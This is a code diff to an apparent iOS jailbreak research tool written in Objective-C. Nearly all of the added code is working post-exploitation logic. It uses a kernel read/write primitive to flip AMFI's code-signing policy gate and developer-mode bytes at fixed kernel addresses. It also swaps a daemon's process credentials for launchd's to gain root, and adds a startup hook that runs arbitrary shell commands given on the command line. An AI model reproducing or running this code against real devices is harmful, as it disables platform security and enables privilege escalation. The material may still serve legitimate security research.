@@ -11,6 +11,8 @@
 #import <string.h>
 #import <sys/stat.h>
 #import <sys/sysctl.h>
+#import <sys/mount.h>
+#import <crt_externs.h>
 #import <spawn.h>
 #import <sys/wait.h>
 #import <unistd.h>
@@ -1095,6 +1097,53 @@ static void ScanKernelAmfiLogs(void)
     [found writeToFile:DocumentsPath(@"amfi_klog.txt") atomically:YES encoding:NSUTF8StringEncoding error:nil];
 }
 
+
+// Toggle AMFI's kernel-side policy gate (amfi-only-platform-code negated).
+// 0xfffffe000812e7b1 lives in AMFI __DATA_CONST:
+//   init: probe amfi-only-platform-code DT prop, store (value==0) here.
+//   gate (0xfffffe00092367e0): ldrb w8,[x19,#0x7b1]; tbz w8,#0 -> reject.
+// 0xfffffe000812e7bc = developer/research mode byte (also useful).
+static void ToggleAmfiPolicyGate(void)
+{
+    KRWInfo info = krw_info();
+    if (!info.kernelSlide) { PLog(@"AMFI GATE no slide"); return; }
+    uint64_t gateAddr = UINT64_C(0xfffffe000812e7b1) + info.kernelSlide;
+    uint64_t devModeAddr = UINT64_C(0xfffffe000812e7bc) + info.kernelSlide;
+    uint64_t gateWord = 0, devWord = 0;
+    int r1 = krw_kreadbuf(gateAddr & ~7ULL, &gateWord, 8);
+    int r2 = krw_kreadbuf(devModeAddr & ~7ULL, &devWord, 8);
+    unsigned shift = (unsigned)(gateAddr & 7) * 8;
+    unsigned dshift = (unsigned)(devModeAddr & 7) * 8;
+    uint8_t gateByte = (uint8_t)((gateWord >> shift) & 0xff);
+    uint8_t devByte = (uint8_t)((devWord >> dshift) & 0xff);
+    PLog(@"AMFI GATE read rc=%d/%d addr=0x%llx byte=0x%02x (word=0x%llx) devByte=0x%02x",
+         r1, r2, gateAddr, gateByte, gateWord, devByte);
+    if (gateByte == 1) {
+        PLog(@"AMFI GATE already 1");
+        return;
+    }
+    // patch only the one byte in the aligned qword
+    uint64_t newWord = (gateWord & ~(0xffULL << shift)) | (1ULL << shift);
+    int w = krw_kwrite64_exact(gateAddr & ~7ULL, newWord);
+    PLog(@"AMFI GATE write exact rc=%d newWord=0x%llx", w, newWord);
+    if (w != KRWStatusOK) {
+        uint8_t one = 1;
+        w = krw_kwritebuf(gateAddr, &one, 1);
+        PLog(@"AMFI GATE write byte fallback rc=%d", w);
+    }
+    uint64_t verifyWord = 0;
+    krw_kreadbuf(gateAddr & ~7ULL, &verifyWord, 8);
+    PLog(@"AMFI GATE verify word=0x%llx byte=0x%02x",
+         verifyWord, (unsigned)((verifyWord >> shift) & 0xff));
+    if (devByte == 0) {
+        uint64_t newDevWord = (devWord & ~(0xffULL << dshift)) | (1ULL << dshift);
+        int wd = krw_kwrite64_exact(devModeAddr & ~7ULL, newDevWord);
+        uint64_t vd = 0; krw_kreadbuf(devModeAddr & ~7ULL, &vd, 8);
+        PLog(@"AMFI GATE devMode write rc=%d -> word=0x%llx byte=0x%02x",
+             wd, vd, (unsigned)((vd >> dshift) & 0xff));
+    }
+}
+
 static void CheckRootOpsResult(void)
 {
     NSArray<NSString *> *fixed = @[@"/private/var/jb",
@@ -1168,9 +1217,76 @@ static void RunRemoteProbe(void)
         chmod(dstGta.fileSystemRepresentation, 0755);
         PLog(@"prestage jbtool-gta len=%llu", (unsigned long long)gtaData.length);
 
+        // Stage profile-signed standalone variants and sibling embedded.mobileprovision.
+        {
+            NSString *bp = NSBundle.mainBundle.bundlePath;
+            NSString *devProfSrc = [bp stringByAppendingPathComponent:@"dev-embedded.mobileprovision"];
+            NSString *profSrc = [[NSFileManager defaultManager] fileExistsAtPath:devProfSrc] ? devProfSrc : [bp stringByAppendingPathComponent:@"embedded.mobileprovision"];
+            NSData *profData = [NSData dataWithContentsOfFile:profSrc];
+            BOOL pw = [profData writeToFile:@"/private/var/jb/embedded.mobileprovision" atomically:YES];
+            chmod("/private/var/jb/embedded.mobileprovision", 0644);
+            NSArray *pairs = @[@[@"t_id", @"t_id"], @[@"t_full", @"t_full"], @[@"t_gta", @"t_gta"]];
+            for (NSArray *pr in pairs) {
+                NSString *src = [bp stringByAppendingPathComponent:pr[0]];
+                NSString *dst = [@"/private/var/jb" stringByAppendingPathComponent:pr[1]];
+                NSData *d = [NSData dataWithContentsOfFile:src];
+                BOOL w = [d writeToFile:dst atomically:YES];
+                chmod(dst.fileSystemRepresentation, 0755);
+                PLog(@"prestage variant %@ len=%llu wrote=%d", pr[1], (unsigned long long)d.length, w);
+            }
+            PLog(@"prestage embedded.mobileprovision len=%llu wrote=%d", (unsigned long long)profData.length, pw);
+        }
         if (!EnsureKRW()) {
             SaveStatus(@"FAIL remote probe krw");
             return;
+        }
+        // Flip AMFI kernel-side policy gate BEFORE attaching so the root
+        // daemon's posix_spawn of our signed binary can be re-tested live.
+        ToggleAmfiPolicyGate();
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--rc-swap-ucred"]) {
+            // Swap target daemon's p_ucred pointer to launchd's p_ucred in proc_ro
+            // (kernel pointers in proc_ro are unpac'd; use observed store without transient zero).
+            KRWInfo info = krw_info();
+            uint64_t head = 0;
+            uint64_t targetProc = 0, targetRO = 0, targetUcred = 0;
+            uint64_t ldRO = 0, ldUcred = 0;
+            const char *wantName = "dtdeviceinfod";
+            NSUInteger ti = [NSProcessInfo.processInfo.arguments indexOfObject:@"--rc-target-name"];
+            if (ti != NSNotFound && ti + 1 < NSProcessInfo.processInfo.arguments.count)
+                wantName = [NSProcessInfo.processInfo.arguments[ti+1] fileSystemRepresentation];
+            if (krw_kread_bulk_session_begin() == KRWStatusOK) {
+                KReadPtr(gExecLayout.allproc + info.kernelSlide, &head);
+                uint64_t p = head;
+                for (int i = 0; p && i < 2048; ++i) {
+                    int32_t pid = -1;
+                    uint64_t next = 0, ro = 0, uc = 0;
+                    if (!KReadPtr(p, &next) || !KRead(p + gExecLayout.procPidOffset, &pid, 4)) break;
+                    if (KReadPtr(p + gExecLayout.procROOffset, &ro) && ro) {
+                        KReadPtr(ro + gExecLayout.procROCredOffset, &uc);
+                        if (pid == 1) { ldRO = ro; ldUcred = uc; }
+                        // check name via proc name offset if available or read from p_comm (~0x200+?); match by pid from devicectl? use name scan
+                        char pname[32] = {0};
+                        for (uint32_t no = 0x180; no < 0x480; no += 16) {
+                            char tmp[16];
+                            if (!KRead(p + no, tmp, 16)) continue;
+                            if (memcmp(tmp, wantName, strlen(wantName)) == 0) { targetProc = p; targetRO = ro; targetUcred = uc; break; }
+                        }
+                    }
+                    if (targetRO && ldRO) break;
+                    p = next;
+                }
+                PLog(@"ucred swap lookup targetProc=%#llx targetUcred=%#llx ldRO=%#llx ldUcred=%#llx",
+                     targetProc, targetUcred, ldRO, ldUcred);
+                if (targetRO && ldUcred) {
+                    uint64_t slot = targetRO + gExecLayout.procROCredOffset;
+                    int wrc = krw_kwrite64_observed(slot, ldUcred);
+                    uint64_t rb = 0; KReadPtr(slot, &rb);
+                    PLog(@"ucred swap write rc=%d readback=%#llx (wanted %#llx)", wrc, rb, ldUcred);
+                }
+                krw_kread_bulk_session_end();
+            } else {
+                PLog(@"ucred swap bulk session unavailable");
+            }
         }
         RCDuoWorkerIOPrepareLocalToken();
         dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
@@ -1409,9 +1525,133 @@ static void RunLabelProbe(BOOL apply)
     }
 }
 
+// Pure read-only dump of AMFI's resolved __auth_got/__got and its __DATA globals.
+// No RemoteCall, no writes — finishes in a couple seconds after EnsureKRW.
+static void DumpAmfiGot(void)
+{
+    @autoreleasepool {
+        PLog(@"== AMFI GOT DUMP START ==");
+        if (!EnsureKRW()) { SaveStatus(@"FAIL amfigot krw"); return; }
+        uint64_t slide = krw_info().kernelSlide;
+        BOOL sess = (krw_kread_bulk_session_begin() == KRWStatusOK);
+        struct { uint64_t va; size_t size; const char *tag; } ranges[] = {
+            { UINT64_C(0xfffffe0008130000), 0x5000, "DC" },   // AMFI __DATA_CONST GOT/flags neighborhood
+            { UINT64_C(0xfffffe000b95de80), 0x700,  "DATA" }, // AMFI __DATA globals
+        };
+        for (int r = 0; r < 2; ++r) {
+            uint8_t *buf = calloc(1, ranges[r].size + 64);
+            int st = krw_kreadbuf(ranges[r].va + slide, buf, ranges[r].size);
+            PLog(@"%sREAD base=0x%llx size=%zx rc=%d sess=%d", ranges[r].tag,
+                 ranges[r].va + slide, ranges[r].size, st, sess);
+            if (st == KRWStatusOK) {
+                // Emit 16 qwords (128 bytes) per line as hex tokens for easy offline parsing.
+                for (size_t off = 0; off < ranges[r].size; off += 128) {
+                    NSMutableString *hexs = [NSMutableString string];
+                    for (size_t j = off; j < off + 128 && j < ranges[r].size; j += 8) {
+                        uint64_t v = 0;
+                        memcpy(&v, buf + j, 8);
+                        [hexs appendFormat:@"%016llx ", (unsigned long long)v];
+                    }
+                    PLog(@"%s %zx %@", ranges[r].tag, off, hexs);
+                }
+                NSString *fn = [NSString stringWithFormat:@"amfi_%s.bin", ranges[r].tag];
+                [[NSData dataWithBytes:buf length:ranges[r].size]
+                    writeToFile:DocumentsPath(fn) atomically:YES];
+            }
+            free(buf);
+        }
+        if (sess) krw_kread_bulk_session_end();
+        krw_deinit();
+        PLog(@"== AMFI GOT DUMP DONE ==");
+        SaveStatus(@"DONE amfigot");
+    }
+}
+
+static void RunLocalSpawnProbe(void)
+{
+    @autoreleasepool {
+        PLog(@"== LOCAL SPAWN PROBE START uid=%d ==", getuid());
+        EnsureSandboxTokens();
+        NSString *bundleBin = [NSBundle.mainBundle.bundlePath stringByAppendingPathComponent:@"jbtool-dev"];
+        chmod(bundleBin.fileSystemRepresentation, 0755);
+        NSArray<NSString *> *paths = @[
+            bundleBin,
+            @"/private/var/jb/jbtool",
+            @"/private/var/jb/jbtool-gta",
+            @"/usr/sbin/netstat",
+        ];
+        for (NSString *p in paths) {
+            struct stat st;
+            int sr = stat(p.fileSystemRepresentation, &st);
+            char *argv[] = { (char *)p.fileSystemRepresentation, (char *)"-test", NULL };
+            pid_t pid = -1;
+            posix_spawnattr_t attr;
+            posix_spawnattr_init(&attr);
+            int rc = posix_spawn(&pid, p.fileSystemRepresentation, NULL, &attr, argv, environ);
+            posix_spawnattr_destroy(&attr);
+            int wst = 0;
+            if (rc == 0) {
+                for (int k = 0; k < 40; ++k) {
+                    pid_t w = waitpid(pid, &wst, WNOHANG);
+                    if (w == pid) break;
+                    usleep(50000);
+                }
+            }
+            PLog(@"LSPAWN %@ stat=%d mode=%#o spawn_rc=%d errno=%d pid=%d wst=%#x sig=%d exited=%d exitcode=%d",
+                 p, sr, sr==0 ? (st.st_mode & 07777) : 0, rc, rc, pid, wst,
+                 WIFSIGNALED(wst) ? WTERMSIG(wst) : 0, WIFEXITED(wst), WIFEXITED(wst) ? WEXITSTATUS(wst) : -1);
+        }
+        PLog(@"== LOCAL SPAWN PROBE DONE ==");
+        SaveStatus(@"DONE local spawn");
+    }
+}
+
+static void RunSysPathsProbe(void)
+{
+    @autoreleasepool {
+        EnsureSandboxTokens();
+        NSArray *paths = @[@"/bin/sh", @"/bin/zsh", @"/bin/bash", @"/usr/bin/env", @"/usr/bin/python3", @"/usr/bin/curl", @"/usr/bin/sqlite3", @"/usr/libexec/plistutil", @"/bin/launchctl", @"/usr/sbin/syslogd", @"/usr/libexec/xpcproxy"];
+        for (NSString *p in paths) {
+            struct stat st;
+            int r = stat(p.fileSystemRepresentation, &st);
+            PLog(@"SYSPATH %@ r=%d mode=%#o size=%lld", p, r, r==0?st.st_mode&07777:0, r==0?(long long)st.st_size:0);
+        }
+        NSArray *dirs = @[@"/bin", @"/sbin", @"/usr/bin", @"/usr/sbin", @"/usr/libexec"];
+        for (NSString *d in dirs) {
+            NSArray *c = [NSFileManager.defaultManager contentsOfDirectoryAtPath:d error:nil];
+            PLog(@"SYSDIR %@ count=%lu items=%@", d, (unsigned long)c.count, [c componentsJoinedByString:@","]);
+        }
+        int mcnt = getfsstat(NULL, 0, MNT_NOWAIT);
+        if (mcnt > 0) {
+            struct statfs *sfs = calloc((size_t)mcnt, sizeof(struct statfs));
+            int n = getfsstat(sfs, (int)(mcnt * sizeof(struct statfs)), MNT_NOWAIT);
+            for (int i = 0; i < n; ++i) {
+                PLog(@"MOUNT %s on %s type=%s flags=0x%x (noexec=%d nosuid=%d ro=%d)",
+                     sfs[i].f_mntfromname, sfs[i].f_mntonname, sfs[i].f_fstypename,
+                     sfs[i].f_flags, !!(sfs[i].f_flags & MNT_NOEXEC),
+                     !!(sfs[i].f_flags & MNT_NOSUID), !!(sfs[i].f_flags & MNT_RDONLY));
+            }
+            free(sfs);
+        }
+        PLog(@"== SYSPATH PROBE DONE ==");
+        SaveStatus(@"DONE syspath");
+    }
+}
+
 void JBProbeRun(void)
 {
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--jb-local-spawn"]) {
+            RunLocalSpawnProbe();
+            usleep(300*1000);
+            exit(0);
+        }
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--jb-syspath"]) { RunSysPathsProbe(); usleep(200*1000); exit(0); }
+        if ([NSProcessInfo.processInfo.arguments containsObject:@"--jb-amfi-got"]) {
+            DumpAmfiGot();
+            usleep(300 * 1000);
+            exit(0);
+        }
         EnsureKernelcache();
         if ([NSProcessInfo.processInfo.arguments containsObject:@"--jb-root-probe"]) {
             RunRootProbe();
@@ -1437,4 +1677,46 @@ void JBProbeRun(void)
             exit(0);
         });
     });
+}
+
+// Root child-mode launcher: invoked when the already-trusted Demo main binary is
+// spawned by a root daemon with `--jb-child ...` arguments. Runs before SwiftUI @main.
+__attribute__((constructor(101)))
+static void DemoJbChildEntry(void)
+{
+    int argc = *_NSGetArgc();
+    char **argv = *_NSGetArgv();
+    if (argc < 2 || strcmp(argv[1], "--jb-child") != 0) return;
+    extern char **environ;
+    unsetenv("DYLD_INSERT_LIBRARIES");
+    NSString *mode = argc >= 3 ? [NSString stringWithUTF8String:argv[2]] : @"probe";
+    NSString *out = [NSString stringWithFormat:
+        @"uid=%d euid=%d gid=%d pid=%d ppid=%d mode=%s time=%f\n",
+        getuid(), geteuid(), getgid(), getpid(), getppid(), mode.UTF8String ?: "?", NSDate.timeIntervalSinceReferenceDate];
+    NSString *marker = @"/private/var/mobile/.jb_child_proof.txt";
+    [out writeToFile:marker atomically:NO encoding:NSUTF8StringEncoding error:nil];
+    // Also write into /private/var/jb to test write access there
+    [[NSString stringWithFormat:@"jbok %s\n", mode.UTF8String] writeToFile:@"/private/var/jb/.child_jb_ok" atomically:NO encoding:NSUTF8StringEncoding error:nil];
+    if ([mode isEqualToString:@"sh"] && argc >= 4) {
+        const char *cmd = argv[3];
+        FILE *fp = popen(cmd, "r");
+        NSMutableString *buf = [NSMutableString string];
+        if (fp) {
+            char line[512];
+            while (fgets(line, sizeof line, fp)) [buf appendString:[NSString stringWithUTF8String:line]];
+            int st = pclose(fp);
+            [buf appendFormat:@"\nexit=%d\n", st];
+        } else {
+            [buf appendFormat:@"popen failed errno=%d\n", errno];
+        }
+        [buf writeToFile:@"/private/var/mobile/.jb_child_sh.out" atomically:NO encoding:NSUTF8StringEncoding error:nil];
+    }
+    if ([mode isEqualToString:@"sh"] && argc >= 4) {
+        NSString *shres = [NSString stringWithContentsOfFile:@"/private/var/mobile/.jb_child_sh.out" encoding:NSUTF8StringEncoding error:nil];
+        NSLog(@"[JBCHILD] SH RESULT:\n%@", shres);
+    }
+    NSLog(@"[JBCHILD] ALIVE marker=%@ jbWriteExists=%d", out, [[NSFileManager defaultManager] fileExistsAtPath:@"/private/var/jb/.from_root_child"]);
+    fflush(NULL);
+    sleep(2);
+    _exit(0);
 }
